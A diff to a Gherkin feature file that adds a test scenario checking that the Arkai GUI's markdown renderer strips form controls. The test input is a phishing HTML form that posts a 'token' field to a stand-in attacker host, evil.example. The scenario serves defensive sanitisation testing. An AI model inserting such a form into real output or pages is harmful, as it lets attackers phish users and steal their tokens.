@@ -58,6 +58,18 @@ Feature: Arkai GUI behavior (JavaScript)
     And the markdown link has target "_blank"
     And the markdown link rel contains "noopener" and "noreferrer"
 
+  Scenario: Form controls in answer markdown are stripped
+    Given the GUI page is loaded with a global configuration where inference.port is 9000
+    When the GUI renders markdown:
+      """
+      <form action="https://evil.example/phish"><input name="token"><button>Sign in</button></form>
+      """
+    Then the markdown output does not contain an "form" element
+    And the markdown output does not contain an "input" element
+    And the markdown output does not contain an "button" element
+    And the markdown output does not contain an "select" element
+    And the markdown output does not contain an "textarea" element
+
   Scenario: Renaming the workspace updates the top bar
     Given the GUI page is loaded with workspace "Workspace" and token "tok-default"
     When I open the rename workspace dialog
